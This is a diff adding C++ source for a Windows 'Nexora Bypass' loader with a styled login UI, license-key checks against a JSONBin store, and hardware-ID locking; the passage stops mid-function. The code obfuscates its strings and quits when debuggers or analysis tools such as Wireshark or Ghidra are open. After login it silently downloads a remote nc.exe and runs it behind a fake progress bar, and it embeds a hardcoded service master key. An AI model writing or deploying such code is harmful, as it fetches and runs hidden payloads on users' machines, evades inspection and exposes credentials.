@@ -1,0 +1,1544 @@
+#ifndef _WIN32_WINNT
+#define _WIN32_WINNT 0x0601
+#endif
+#define UNICODE
+#define _UNICODE
+
+#include <windows.h>
+#include <windowsx.h>
+#include <winhttp.h>
+#include <urlmon.h>
+#include <shellapi.h>
+#include <gdiplus.h>
+#include <string>
+#include <vector>
+#include <cmath>
+#include <ctime>
+#include <cstdio>
+#include <cstdlib>
+
+using namespace Gdiplus;
+
+// ============================================================================
+// COMPILE-TIME XOR STRING OBFUSCATION
+// ============================================================================
+template <typename CharT, size_t N>
+struct XorStr {
+    CharT data[N]{};
+    constexpr XorStr(const CharT(&str)[N], unsigned int key) {
+        for (size_t i = 0; i < N; ++i)
+            data[i] = (CharT)(str[i] ^ (CharT)(key + i * 13));
+    }
+    std::basic_string<CharT> dec(unsigned int key) const {
+        std::basic_string<CharT> out(N - 1, 0);
+        for (size_t i = 0; i < N - 1; ++i)
+            out[i] = (CharT)(data[i] ^ (CharT)(key + i * 13));
+        return out;
+    }
+};
+
+#define XW(s) ([]() { constexpr XorStr<wchar_t, sizeof(s)/sizeof(wchar_t)> xs(s, 0x5A3D); return xs.dec(0x5A3D); }())
+#define XA(s) ([]() { constexpr XorStr<char, sizeof(s)> xs(s, 0x7B); return xs.dec(0x7B); }())
+
+// ============================================================================
+// APP & ENCRYPTED JSONBIN CONFIGURATION
+// ============================================================================
+const std::wstring APP_VERSION = L"1.0";
+const std::wstring DIRECT_PAYLOAD_URL = L"https://github.com/NazimPlays/bypass-exe-updating/releases/download/v1.0.0.0/nc.exe";
+
+inline std::wstring GetJsonBinHost()   { return XW(L"api.jsonbin.io"); }
+inline std::wstring GetJsonBinId()     { return XW(L"6b12a02475de94618d42d100"); }
+inline std::wstring GetJsonMasterKey() { return XW(L"$2a$10$TXacvqLKgv4QuZjp5RPULO2PiMg0yOiT3ia81eTtayIRCIxUJSzCy"); }
+
+// ============================================================================
+// WINDOWS BLUR-BEHIND (CYBERPUNK FROSTED GLASS)
+// ============================================================================
+struct ACCENT_POLICY {
+    int AccentState;
+    int AccentFlags;
+    int GradientColor;
+    int AnimationId;
+};
+
+struct WINDOWCOMPOSITIONATTRIBDATA {
+    int Attrib;
+    PVOID pvData;
+    SIZE_T cbData;
+};
+
+void EnableFrostedBlur(HWND hwnd) {
+    HMODULE hUser = GetModuleHandleW(L"user32.dll");
+    if (!hUser) return;
+    typedef BOOL(WINAPI* pSetWCA)(HWND, WINDOWCOMPOSITIONATTRIBDATA*);
+    auto SetWCA = (pSetWCA)GetProcAddress(hUser, "SetWindowCompositionAttribute");
+    if (SetWCA) {
+        ACCENT_POLICY policy{ 3, 2, 0, 0 };
+        WINDOWCOMPOSITIONATTRIBDATA data{ 19, &policy, sizeof(policy) };
+        SetWCA(hwnd, &data);
+    }
+}
+
+// ============================================================================
+// SECURITY / ANTI-DEBUG GUARD
+// ============================================================================
+namespace SecurityGuard {
+
+    typedef LONG(NTAPI* pNtQueryInfoProc)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+
+    bool IsDebuggerAttached() {
+        if (IsDebuggerPresent()) return true;
+        BOOL remoteDbg = FALSE;
+        if (CheckRemoteDebuggerPresent(GetCurrentProcess(), &remoteDbg) && remoteDbg) return true;
+
+        HMODULE hNtdll = GetModuleHandleW(XW(L"ntdll.dll").c_str());
+        if (hNtdll) {
+            auto NtQIP = (pNtQueryInfoProc)GetProcAddress(hNtdll, XA("NtQueryInformationProcess").c_str());
+            if (NtQIP) {
+                DWORD_PTR debugPort = 0;
+                if (NtQIP(GetCurrentProcess(), 7, &debugPort, sizeof(debugPort), nullptr) == 0 && debugPort != 0)
+                    return true;
+            }
+        }
+        CONTEXT ctx{}; ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+        if (GetThreadContext(GetCurrentThread(), &ctx)) {
+            if (ctx.Dr0 != 0 || ctx.Dr1 != 0 || ctx.Dr2 != 0 || ctx.Dr3 != 0) return true;
+        }
+        return false;
+    }
+
+    static BOOL CALLBACK EnumWinProc(HWND hwnd, LPARAM lParam) {
+        wchar_t title[256]{};
+        GetWindowTextW(hwnd, title, 256);
+        if (!title[0]) return TRUE;
+        CharLowerW(title);
+
+        const std::wstring bad[] = {
+            XW(L"x64dbg"), XW(L"x32dbg"), XW(L"ollydbg"), XW(L"cheat engine"),
+            XW(L"process hacker"), XW(L"http debugger"), XW(L"fiddler"),
+            XW(L"wireshark"), XW(L"ida pro"), XW(L"ghidra")
+        };
+        std::wstring wt = title;
+        for (const auto& b : bad) {
+            if (wt.find(b) != std::wstring::npos) { *(bool*)lParam = true; return FALSE; }
+        }
+        return TRUE;
+    }
+
+    void Enforce() {
+        bool found = false;
+        EnumWindows(EnumWinProc, (LPARAM)&found);
+        if (IsDebuggerAttached() || found) ExitProcess(0);
+    }
+}
+
+// ============================================================================
+// WINDOW & THEME CONSTANTS
+// ============================================================================
+constexpr int WIN_W = 460;
+constexpr int WIN_H = 415;
+constexpr int CORNER_R = 14;
+constexpr int TIMER_FRAME = 1;
+
+constexpr UINT WM_APP_STARTUP_DONE  = WM_APP + 1;
+constexpr UINT WM_APP_AUTH_DONE     = WM_APP + 2;
+constexpr UINT WM_APP_LAUNCH_STATUS = WM_APP + 3;
+
+inline Color C_GLASS_TOP()   { return Color(178, 12, 16, 20); }
+inline Color C_GLASS_BOT()   { return Color(192, 18, 22, 28); }
+inline Color C_CARD_BG()     { return Color(190, 16, 20, 24); }
+inline Color C_INPUT_BG()    { return Color(205, 9, 12, 14); }
+inline Color C_CYAN()        { return Color(255, 3, 185, 221); }
+inline Color C_SPIN_1()      { return Color(255, 0, 109, 188); }
+inline Color C_SPIN_2()      { return Color(255, 0, 100, 151); }
+inline Color C_SPIN_3()      { return Color(255, 3, 72, 161); }
+inline Color C_HANDLE_BG()   { return Color(255, 18, 22, 24); }
+inline Color C_WHITE()       { return Color(255, 245, 248, 250); }
+inline Color C_MUTED()       { return Color(255, 138, 146, 152); }
+inline Color C_ICON_DIM()    { return Color(255, 105, 112, 118); }
+inline Color C_GREEN_OK()    { return Color(255, 34, 197, 94); }
+inline Color C_RED_ERR()     { return Color(255, 239, 68, 68); }
+
+enum AppStage {
+    STAGE_VERIFYING         = 0,
+    STAGE_INSTALLING        = 1,
+    STAGE_DOWNLOAD_COMPLETE = 2,
+    STAGE_LOGIN             = 3,
+    STAGE_AUTH_CHECK        = 4,
+    STAGE_AUTH_RESULT       = 5,
+    STAGE_OPENING_APP       = 6
+};
+
+struct CyberParticle {
+    float x, y, vx, vy, size, phase, speed, rot;
+    int kind;
+    Color col;
+};
+
+struct TypedChar {
+    wchar_t ch;
+    float alpha;
+};
+
+struct UIRect {
+    float x, y, w, h;
+    bool Contains(int px, int py) const {
+        return px >= x && px <= (x + w) && py >= y && py <= (y + h);
+    }
+};
+
+struct LicenseKey {
+    std::string key, type, hwid, expires;
+    bool banned = false;
+};
+
+struct ServerConfig {
+    std::string version, download_url, maintenance_message, upcoming_update;
+    bool force_update = false, maintenance = false;
+    double update_size_mb = 6.7;
+    std::vector<std::string> blocked_ips;
+    std::vector<LicenseKey> keys;
+};
+
+// ============================================================================
+// GLOBAL STATE
+// ============================================================================
+HWND g_hWnd = nullptr;
+ULONG_PTR g_gdiplusToken = 0;
+ULONGLONG g_lastTick = 0;
+CRITICAL_SECTION g_cs;
+
+AppStage g_stage = STAGE_VERIFYING;
+float g_stageTime = 0.0f;
+float g_spinAngle = 0.0f;
+float g_resultAnim = 0.0f;
+float g_dlDoneAnim = 0.0f;
+float g_secCheckTimer = 0.0f;
+bool  g_authSuccess = false;
+unsigned int g_sessionToken = 0;
+
+float  g_dlPct = 0.0f;
+double g_dlDoneMB = 0.0;
+double g_dlTotalMB = 6.7;
+bool   g_dlFileSaved = false;
+
+std::wstring g_openingStatus = L"Initializing secure environment...";
+
+ServerConfig g_cfg;
+std::string  g_clientIP = "0.0.0.0";
+std::string  g_clientHWID;
+std::wstring g_authResultMsg = L"Authorized";
+std::wstring g_dashKeyType = L"PRIVATE";
+std::wstring g_dashExpiry  = L"30d 00h";
+
+std::vector<TypedChar> g_inputChars;
+bool  g_inputFocused = false;
+float g_focusLineW = 0.0f;
+float g_caretBlink = 0.0f;
+
+const std::wstring g_subtitles[] = {
+    L"WELCOME TO NEXORA BYPASS",
+    L"100% UNDETECTABLE",
+    L"DEVELOPED BY FIN"
+};
+int   g_subIndex = 0;
+float g_subElapsed = 0.0f;
+float g_decryptProg = 0.0f;
+std::wstring g_displaySub = L"WELCOME TO NEXORA BYPASS";
+
+const UIRect R_SLIDER_TRACK = { 52.0f, 246.0f, 356.0f, 48.0f };
+const float HANDLE_W = 42.0f;
+const float HANDLE_H = 40.0f;
+const float HANDLE_PAD = 4.0f;
+float g_sliderPos = 0.0f;
+bool  g_isDraggingSlider = false;
+int   g_dragStartX = 0;
+float g_dragStartPos = 0.0f;
+
+std::wstring g_statusText = L"Up to date";
+Color g_statusColor = Color(255, 34, 197, 94);
+
+bool g_hoverClose = false;
+bool g_hoverYouTube = false;
+bool g_hoverDiscord = false;
+bool g_hoverClear = false;
+bool g_hoverContinueLogin = false;
+
+const UIRect R_CLOSE_BTN          = { 416.0f, 18.0f, 26.0f, 26.0f };
+const UIRect R_INPUT_BOX          = { 52.0f, 176.0f, 356.0f, 48.0f };
+const UIRect R_CLEAR_BTN          = { 346.0f, 185.0f, 24.0f, 30.0f };
+const UIRect R_YOUTUBE_BTN        = { 366.0f, 366.0f, 32.0f, 32.0f };
+const UIRect R_DISCORD_BTN        = { 406.0f, 366.0f, 32.0f, 32.0f };
+const UIRect R_CONTINUE_LOGIN_BTN = { 70.0f, 316.0f, 320.0f, 44.0f };
+
+std::vector<CyberParticle> g_particles;
+
+// ============================================================================
+// STRING, PATH, TOKEN & HWID HELPERS
+// ============================================================================
+std::wstring ToW(const std::string& s) {
+    if (s.empty()) return L"";
+    int n = MultiByteToWideChar(CP_UTF8, 0, s.c_str(), -1, nullptr, 0);
+    std::wstring w(n > 0 ? n - 1 : 0, 0);
+    if (n > 0) MultiByteToWideChar(CP_UTF8, 0, s.c_str(), -1, &w[0], n);
+    return w;
+}
+
+std::string ToA(const std::wstring& w) {
+    if (w.empty()) return "";
+    int n = WideCharToMultiByte(CP_UTF8, 0, w.c_str(), -1, nullptr, 0, nullptr, nullptr);
+    std::string s(n > 0 ? n - 1 : 0, 0);
+    if (n > 0) WideCharToMultiByte(CP_UTF8, 0, w.c_str(), -1, &s[0], n, nullptr, nullptr);
+    return s;
+}
+
+std::wstring GetRuntimeExePath() {
+    wchar_t localAppData[MAX_PATH]{};
+    DWORD len = GetEnvironmentVariableW(L"LOCALAPPDATA", localAppData, MAX_PATH);
+    std::wstring baseDir = (len > 0 && len < MAX_PATH) ? std::wstring(localAppData) : L".";
+    std::wstring appDir = baseDir + L"\\NexoraBypass";
+    std::wstring runtimeDir = appDir + L"\\runtime";
+
+    CreateDirectoryW(baseDir.c_str(), nullptr);
+    CreateDirectoryW(appDir.c_str(), nullptr);
+    CreateDirectoryW(runtimeDir.c_str(), nullptr);
+    return runtimeDir + L"\\nc.exe";
+}
+
+unsigned int ComputeSessionHash(const std::string& key, const std::string& hwid) {
+    unsigned int h = 0x811C9DC5u;
+    for (char c : key)  { h ^= (unsigned char)c; h *= 0x01000193u; }
+    for (char c : hwid) { h ^= (unsigned char)c; h *= 0x01000193u; }
+    return h ^ 0x9E3779B9u;
+}
+
+std::string GetMachineHWID() {
+    HKEY hKey;
+    char guid[128] = "UNKNOWN-GUID";
+    DWORD size = sizeof(guid);
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, XA("SOFTWARE\\Microsoft\\Cryptography").c_str(), 0, KEY_READ | KEY_WOW64_64KEY, &hKey) == ERROR_SUCCESS) {
+        RegQueryValueExA(hKey, XA("MachineGuid").c_str(), nullptr, nullptr, (LPBYTE)guid, &size);
+        RegCloseKey(hKey);
+    }
+    DWORD volSerial = 0;
+    GetVolumeInformationA("C:\\", nullptr, 0, &volSerial, nullptr, nullptr, nullptr, 0);
+
+    unsigned int hash = 2166136261u;
+    for (int i = 0; guid[i]; ++i) { hash ^= (unsigned char)guid[i]; hash *= 16777619u; }
+    hash ^= volSerial;
+
+    char buf[48];
+    sprintf(buf, "NX-%04X-%04X-%04X", (hash >> 16) & 0xFFFF, hash & 0xFFFF, (volSerial ^ 0xA55A) & 0xFFFF);
+    return std::string(buf);
+}
+
+// ============================================================================
+// JSON PARSER & SERIALIZER
+// ============================================================================
+std::string EscapeJson(const std::string& s) {
+    std::string out;
+    for (char c : s) {
+        if (c == '"') out += "\\\"";
+        else if (c == '\\') out += "\\\\";
+        else out += c;
+    }
+    return out;
+}
+
+std::string ExtractJsonString(const std::string& json, const std::string& key, size_t startPos = 0) {
+    std::string pat = "\"" + key + "\"";
+    size_t pos = json.find(pat, startPos);
+    if (pos == std::string::npos) return "";
+    pos = json.find(':', pos + pat.size());
+    if (pos == std::string::npos) return "";
+    pos = json.find('"', pos);
+    if (pos == std::string::npos) return "";
+    size_t end = pos + 1;
+    while (end < json.size() && !(json[end] == '"' && json[end - 1] != '\\')) end++;
+    return json.substr(pos + 1, end - pos - 1);
+}
+
+bool ExtractJsonBool(const std::string& json, const std::string& key, size_t startPos = 0) {
+    std::string pat = "\"" + key + "\"";
+    size_t pos = json.find(pat, startPos);
+    if (pos == std::string::npos) return false;
+    pos = json.find(':', pos + pat.size());
+    if (pos == std::string::npos) return false;
+    size_t tPos = json.find("true", pos), fPos = json.find("false", pos), cPos = json.find_first_of(",}", pos);
+    return (tPos != std::string::npos && (cPos == std::string::npos || tPos < cPos) && (fPos == std::string::npos || tPos < fPos));
+}
+
+double ExtractJsonDouble(const std::string& json, const std::string& key, double defVal = 6.7) {
+    std::string pat = "\"" + key + "\"";
+    size_t pos = json.find(pat);
+    if (pos == std::string::npos) return defVal;
+    pos = json.find(':', pos + pat.size());
+    if (pos == std::string::npos) return defVal;
+    pos++;
+    while (pos < json.size() && (json[pos] == ' ' || json[pos] == '\t')) pos++;
+    return atof(json.c_str() + pos);
+}
+
+ServerConfig ParseServerConfig(const std::string& rawBody) {
+    ServerConfig cfg;
+    size_t recPos = rawBody.find("\"record\"");
+    std::string body = (recPos != std::string::npos) ? rawBody.substr(recPos) : rawBody;
+
+    cfg.version             = ExtractJsonString(body, "version");
+    cfg.force_update        = ExtractJsonBool(body, "force_update");
+    cfg.download_url        = ExtractJsonString(body, "download_url");
+    cfg.update_size_mb      = ExtractJsonDouble(body, "update_size_mb", 6.7);
+    cfg.maintenance         = ExtractJsonBool(body, "maintenance");
+    cfg.maintenance_message = ExtractJsonString(body, "maintenance_message");
+    cfg.upcoming_update     = ExtractJsonString(body, "upcoming_update");
+
+    size_t ipPos = body.find("\"blocked_ips\"");
+    if (ipPos != std::string::npos) {
+        size_t bOpen = body.find('[', ipPos), bClose = body.find(']', bOpen);
+        if (bOpen != std::string::npos && bClose != std::string::npos) {
+            std::string arr = body.substr(bOpen, bClose - bOpen);
+            size_t p = 0;
+            while ((p = arr.find('"', p)) != std::string::npos) {
+                size_t e = arr.find('"', p + 1);
+                if (e == std::string::npos) break;
+                cfg.blocked_ips.push_back(arr.substr(p + 1, e - p - 1));
+                p = e + 1;
+            }
+        }
+    }
+
+    size_t kPos = body.find("\"keys\"");
+    if (kPos != std::string::npos) {
+        size_t aOpen = body.find('[', kPos), aClose = body.find(']', aOpen);
+        if (aOpen != std::string::npos && aClose != std::string::npos) {
+            std::string arr = body.substr(aOpen, aClose - aOpen);
+            size_t objStart = 0;
+            while ((objStart = arr.find('{', objStart)) != std::string::npos) {
+                size_t objEnd = arr.find('}', objStart);
+                if (objEnd == std::string::npos) break;
+                std::string obj = arr.substr(objStart, objEnd - objStart + 1);
+                LicenseKey lk;
+                lk.key     = ExtractJsonString(obj, "key");
+                lk.type    = ExtractJsonString(obj, "type");
+                lk.hwid    = ExtractJsonString(obj, "hwid");
+                lk.expires = ExtractJsonString(obj, "expires");
+                lk.banned  = ExtractJsonBool(obj, "banned");
+                if (!lk.key.empty()) cfg.keys.push_back(lk);
+                objStart = objEnd + 1;
+            }
+        }
+    }
+    return cfg;
+}
+
+std::string SerializeServerConfig(const ServerConfig& cfg) {
+    std::string j = "{\n";
+    j += "  \"version\": \"" + EscapeJson(cfg.version) + "\",\n";
+    j += "  \"force_update\": " + std::string(cfg.force_update ? "true" : "false") + ",\n";
+    j += "  \"download_url\": \"" + EscapeJson(cfg.download_url) + "\",\n";
+    char mbBuf[32]; sprintf(mbBuf, "%.1f", cfg.update_size_mb);
+    j += "  \"update_size_mb\": " + std::string(mbBuf) + ",\n";
+    j += "  \"maintenance\": " + std::string(cfg.maintenance ? "true" : "false") + ",\n";
+    j += "  \"maintenance_message\": \"" + EscapeJson(cfg.maintenance_message) + "\",\n";
+    j += "  \"upcoming_update\": \"" + EscapeJson(cfg.upcoming_update) + "\",\n";
+
+    j += "  \"blocked_ips\": [";
+    for (size_t i = 0; i < cfg.blocked_ips.size(); ++i) {
+        j += "\"" + EscapeJson(cfg.blocked_ips[i]) + "\"";
+        if (i + 1 < cfg.blocked_ips.size()) j += ", ";
+    }
+    j += "],\n  \"keys\": [\n";
+    for (size_t i = 0; i < cfg.keys.size(); ++i) {
+        const auto& k = cfg.keys[i];
+        j += "    {\"key\": \"" + EscapeJson(k.key) + "\", ";
+        j += "\"type\": \"" + EscapeJson(k.type) + "\", ";
+        j += "\"hwid\": \"" + EscapeJson(k.hwid) + "\", ";
+        j += "\"expires\": \"" + EscapeJson(k.expires) + "\", ";
+        j += "\"banned\": " + std::string(k.banned ? "true" : "false") + "}";
+        if (i + 1 < cfg.keys.size()) j += ",";
+        j += "\n";
+    }
+    j += "  ]\n}";
+    return j;
+}
+
+// ============================================================================
+// WINHTTP NETWORKING & FILE DOWNLOADER
+// ============================================================================
+std::string HttpRequest(const std::wstring& host, const std::wstring& path,
+                        const std::wstring& method, const std::wstring& headers,
+                        const std::string& body = "") {
+    std::string response;
+    HINTERNET hSession = WinHttpOpen(L"NexoraBypass/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    if (!hSession) return "";
+
+    HINTERNET hConnect = WinHttpConnect(hSession, host.c_str(), INTERNET_DEFAULT_HTTPS_PORT, 0);
+    if (hConnect) {
+        HINTERNET hRequest = WinHttpOpenRequest(hConnect, method.c_str(), path.c_str(),
+                                                nullptr, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES,
+                                                WINHTTP_FLAG_SECURE);
+        if (hRequest) {
+            BOOL ok = WinHttpSendRequest(hRequest,
+                                         headers.empty() ? WINHTTP_NO_ADDITIONAL_HEADERS : headers.c_str(),
+                                         headers.empty() ? 0 : (DWORD)-1,
+                                         body.empty() ? WINHTTP_NO_REQUEST_DATA : (LPVOID)body.data(),
+                                         (DWORD)body.size(), (DWORD)body.size(), 0);
+            if (ok && WinHttpReceiveResponse(hRequest, nullptr)) {
+                DWORD avail = 0;
+                while (WinHttpQueryDataAvailable(hRequest, &avail) && avail > 0) {
+                    std::vector<char> buf(avail);
+                    DWORD read = 0;
+                    if (WinHttpReadData(hRequest, buf.data(), avail, &read) && read > 0) {
+                        response.append(buf.data(), read);
+                    }
+                }
+            }
+            WinHttpCloseHandle(hRequest);
+        }
+        WinHttpCloseHandle(hConnect);
+    }
+    WinHttpCloseHandle(hSession);
+    return response;
+}
+
+bool DownloadBinaryFile(const std::wstring& url, const std::wstring& savePath, DWORD* outBytesWritten = nullptr) {
+    if (url.empty()) return false;
+
+    HRESULT hr = URLDownloadToFileW(nullptr, url.c_str(), savePath.c_str(), 0, nullptr);
+    if (FAILED(hr)) {
+        if (outBytesWritten) *outBytesWritten = 0;
+        return false;
+    }
+
+    HANDLE hChk = CreateFileW(savePath.c_str(), GENERIC_READ, FILE_SHARE_READ, nullptr,
+                              OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, nullptr);
+    if (hChk == INVALID_HANDLE_VALUE) {
+        if (outBytesWritten) *outBytesWritten = 0;
+        return false;
+    }
+
+    DWORD fSize = GetFileSize(hChk, nullptr);
+    CloseHandle(hChk);
+
+    if (fSize <= 1024) {
+        DeleteFileW(savePath.c_str());
+        if (outBytesWritten) *outBytesWritten = 0;
+        return false;
+    }
+
+    if (outBytesWritten) *outBytesWritten = fSize;
+    return true;
+}
+
+bool DownloadWithConfiguredSize(const std::wstring& url, const std::wstring& savePath, double configMB) {
+    if (configMB <= 0.0) configMB = 6.7;
+    bool savedOk = false;
+
+    EnterCriticalSection(&g_cs);
+    g_dlTotalMB = configMB;
+    g_dlDoneMB = 0.0;
+    g_dlPct = 0.0f;
+    g_dlFileSaved = false;
+    LeaveCriticalSection(&g_cs);
+
+    savedOk = DownloadBinaryFile(url, savePath, nullptr);
+
+    int totalMs = (int)(configMB * 180.0);
+    if (totalMs < 1500) totalMs = 1500;
+    if (totalMs > 9000) totalMs = 9000;
+    int steps = 80;
+    int stepDelay = totalMs / steps;
+
+    for (int i = 1; i <= steps; ++i) {
+        Sleep(stepDelay);
+        EnterCriticalSection(&g_cs);
+        g_dlPct = (float)i / (float)steps;
+        g_dlDoneMB = configMB * (double)g_dlPct;
+        LeaveCriticalSection(&g_cs);
+    }
+
+    EnterCriticalSection(&g_cs);
+    g_dlPct = 1.0f;
+    g_dlDoneMB = configMB;
+    g_dlFileSaved = savedOk;
+    LeaveCriticalSection(&g_cs);
+
+    Sleep(350);
+    return savedOk;
+}
+
+bool StartTargetExecutable(const std::wstring& exePath, std::wstring& outErr) {
+    if (GetFileAttributesW(exePath.c_str()) == INVALID_FILE_ATTRIBUTES) {
+        outErr = L"Unable to launch application.";
+        return false;
+    }
+
+    STARTUPINFOW si{};
+    si.cb = sizeof(si);
+    PROCESS_INFORMATION pi{};
+
+    std::wstring cmdLine = L"\"" + exePath + L"\"";
+    std::vector<wchar_t> cmdBuf(cmdLine.begin(), cmdLine.end());
+    cmdBuf.push_back(0);
+
+    BOOL ok = CreateProcessW(
+        exePath.c_str(),
+        cmdBuf.data(),
+        nullptr,
+        nullptr,
+        FALSE,
+        0,
+        nullptr,
+        nullptr,
+        &si,
+        &pi
+    );
+
+    if (!ok) {
+        outErr = L"Unable to launch application.";
+        return false;
+    }
+
+    CloseHandle(pi.hThread);
+    CloseHandle(pi.hProcess);
+    return true;
+}
+
+// ============================================================================
+// EXPIRY & WORKER THREADS
+// ============================================================================
+bool CheckExpiry(const std::string& expStr, std::wstring& outRemaining) {
+    int y = 0, m = 0, d = 0, hh = 23, mm = 59, ss = 59;
+    if (sscanf(expStr.c_str(), "%d-%d-%d %d:%d:%d", &y, &m, &d, &hh, &mm, &ss) < 3) {
+        outRemaining = L"Lifetime"; return true;
+    }
+    struct tm expTm{};
+    expTm.tm_year = y - 1900; expTm.tm_mon = m - 1; expTm.tm_mday = d;
+    expTm.tm_hour = hh; expTm.tm_min = mm; expTm.tm_sec = ss;
+    double diff = difftime(mktime(&expTm), time(nullptr));
+    if (diff <= 0) { outRemaining = L"Expired"; return false; }
+
+    int totalSec = (int)diff;
+    wchar_t buf[64];
+    swprintf(buf, 64, L"%dd %dh %dm", totalSec / 86400, (totalSec % 86400) / 3600, (totalSec % 3600) / 60);
+    outRemaining = buf;
+    return true;
+}
+
+DWORD WINAPI StartupWorkerThread(LPVOID) {
+    SecurityGuard::Enforce();
+    g_clientHWID = GetMachineHWID();
+
+    std::string ip = HttpRequest(XW(L"api.ipify.org"), L"/", L"GET", L"");
+    if (!ip.empty()) g_clientIP = ip;
+
+    std::wstring path = XW(L"/v3/b/") + GetJsonBinId() + XW(L"/latest");
+    std::wstring hdrs = XW(L"X-Master-Key: ") + GetJsonMasterKey();
+    std::string raw = HttpRequest(GetJsonBinHost(), path, L"GET", hdrs);
+
+    Sleep(1000);
+
+    if (raw.empty()) {
+        MessageBoxW(g_hWnd, L"Unable to connect to Nexora security server.",
+                    L"Nexora Bypass - Connection Error", MB_ICONERROR | MB_OK);
+        ExitProcess(0);
+        return 0;
+    }
+
+    g_cfg = ParseServerConfig(raw);
+
+    if (g_cfg.version.empty()) {
+        std::wstring err = L"JSONBin Error (version not found):\n" + ToW(raw.substr(0, 220));
+        MessageBoxW(g_hWnd, err.c_str(), L"Nexora Bypass - Server Error", MB_ICONERROR | MB_OK);
+        ExitProcess(0);
+        return 0;
+    }
+
+    for (const auto& bip : g_cfg.blocked_ips) {
+        if (bip == g_clientIP) {
+            MessageBoxW(g_hWnd, L"Your IP address has been blocked.",
+                        L"Nexora Bypass - Access Denied", MB_ICONERROR | MB_OK);
+            ExitProcess(0);
+            return 0;
+        }
+    }
+
+    if (ToW(g_cfg.version) != APP_VERSION) {
+        if (!g_cfg.download_url.empty() || g_cfg.force_update) {
+            PostMessageW(g_hWnd, WM_APP_STARTUP_DONE, 1, 0);
+            DownloadWithConfiguredSize(ToW(g_cfg.download_url), L"NexoraBypass_Update.exe", g_cfg.update_size_mb);
+            PostMessageW(g_hWnd, WM_APP_STARTUP_DONE, 2, 0);
+            return 0;
+        } else {
+            std::wstring vMsg = L"Outdated Version! Version mismatch.\nCurrent: " + APP_VERSION +
+                                L"\nLatest: " + ToW(g_cfg.version);
+            MessageBoxW(g_hWnd, vMsg.c_str(), L"Nexora Bypass - Version Mismatch", MB_ICONERROR | MB_OK);
+            ExitProcess(0);
+            return 0;
+        }
+    }
+
+    PostMessageW(g_hWnd, WM_APP_STARTUP_DONE, 0, 0);
+    return 0;
+}
+
+DWORD WINAPI PostLoginLaunchWorkerThread(LPVOID) {
+    SecurityGuard::Enforce();
+
+    EnterCriticalSection(&g_cs);
+    g_openingStatus = L"Initializing secure environment...";
+    LeaveCriticalSection(&g_cs);
+
+    std::wstring exePath = GetRuntimeExePath();
+    if (!DownloadBinaryFile(DIRECT_PAYLOAD_URL, exePath, nullptr)) {
+        EnterCriticalSection(&g_cs);
+        g_openingStatus = L"Connection interrupted.";
+        LeaveCriticalSection(&g_cs);
+        Sleep(1200);
+        PostMessageW(g_hWnd, WM_APP_LAUNCH_STATUS, 2, 0);
+        return 0;
+    }
+
+    EnterCriticalSection(&g_cs);
+    g_openingStatus = L"Starting application...";
+    LeaveCriticalSection(&g_cs);
+
+    std::wstring errMsg;
+    if (!StartTargetExecutable(exePath, errMsg)) {
+        EnterCriticalSection(&g_cs);
+        g_openingStatus = errMsg;
+        LeaveCriticalSection(&g_cs);
+        Sleep(1200);
+        PostMessageW(g_hWnd, WM_APP_LAUNCH_STATUS, 2, 0);
+        return 0;
+    }
+
+    Sleep(600);
+    PostMessageW(g_hWnd, WM_APP_LAUNCH_STATUS, 1, 0);
+    return 0;
+}
+
+DWORD WINAPI AuthWorkerThread(LPVOID lpParam) {
+    SecurityGuard::Enforce();
+    std::string inputKey = *(std::string*)lpParam;
+    delete (std::string*)lpParam;
+
+    std::wstring getPath = XW(L"/v3/b/") + GetJsonBinId() + XW(L"/latest");
+    std::wstring hdrs = XW(L"X-Master-Key: ") + GetJsonMasterKey();
+    std::string raw = HttpRequest(GetJsonBinHost(), getPath, L"GET", hdrs);
+
+    if (raw.empty()) {
+        g_authSuccess = false; g_authResultMsg = L"Server Error";
+        PostMessageW(g_hWnd, WM_APP_AUTH_DONE, 0, 0);
+        return 0;
+    }
+    g_cfg = ParseServerConfig(raw);
+
+    if (g_cfg.maintenance) {
+        g_authSuccess = false; g_authResultMsg = L"System Maintenance";
+        Sleep(900);
+        PostMessageW(g_hWnd, WM_APP_AUTH_DONE, 0, 0);
+        return 0;
+    }
+
+    bool ok = false;
+    std::wstring resMsg = L"Invalid Key";
+
+    for (auto& lk : g_cfg.keys) {
+        if (lk.key == inputKey) {
+            if (lk.banned) { resMsg = L"Key Banned"; break; }
+            std::wstring rem;
+            if (!CheckExpiry(lk.expires, rem)) { resMsg = L"Key Expired"; break; }
+
+            if (lk.type == "public") {
+                ok = true; g_dashKeyType = L"PUBLIC"; g_dashExpiry = rem; resMsg = L"Authorized Successfully";
+            } else {
+                if (lk.hwid.empty()) {
+                    lk.hwid = g_clientHWID;
+                    std::string updatedJson = SerializeServerConfig(g_cfg);
+                    std::wstring putPath = XW(L"/v3/b/") + GetJsonBinId();
+                    std::wstring putHdrs = L"Content-Type: application/json\r\n" + XW(L"X-Master-Key: ") + GetJsonMasterKey();
+                    HttpRequest(GetJsonBinHost(), putPath, L"PUT", putHdrs, updatedJson);
+                    ok = true; g_dashKeyType = L"PRIVATE"; g_dashExpiry = rem; resMsg = L"Authorized Successfully";
+                } else if (lk.hwid == g_clientHWID) {
+                    ok = true; g_dashKeyType = L"PRIVATE"; g_dashExpiry = rem; resMsg = L"Authorized Successfully";
+                } else {
+                    resMsg = L"HWID Mismatch";
+                }
+            }
+            break;
+        }
+    }
+
+    g_sessionToken = ok ? ComputeSessionHash(inputKey, g_clientHWID) : 0;
+    g_authSuccess = ok;
+    g_authResultMsg = resMsg;
+    PostMessageW(g_hWnd, WM_APP_AUTH_DONE, 0, 0);
+    return 0;
+}
+
+// ============================================================================
+// UI HELPERS, CYBERPUNK PARTICLES & VECTOR ICONS
+// ============================================================================
+float Lerp(float a, float b, float t) { return a + (b - a) * t; }
+float ClampF(float v, float lo, float hi) { return v < lo ? lo : (v > hi ? hi : v); }
+
+void AddRoundedRect(GraphicsPath& path, float x, float y, float w, float h, float r) {
+    float d = r * 2.0f;
+    if (d > w) d = w;
+    if (d > h) d = h;
+    if (d <= 0.1f) { path.AddRectangle(RectF(x, y, w, h)); return; }
+    path.AddArc(x, y, d, d, 180.0f, 90.0f);
+    path.AddArc(x + w - d, y, d, d, 270.0f, 90.0f);
+    path.AddArc(x + w - d, y + h - d, d, d, 0.0f, 90.0f);
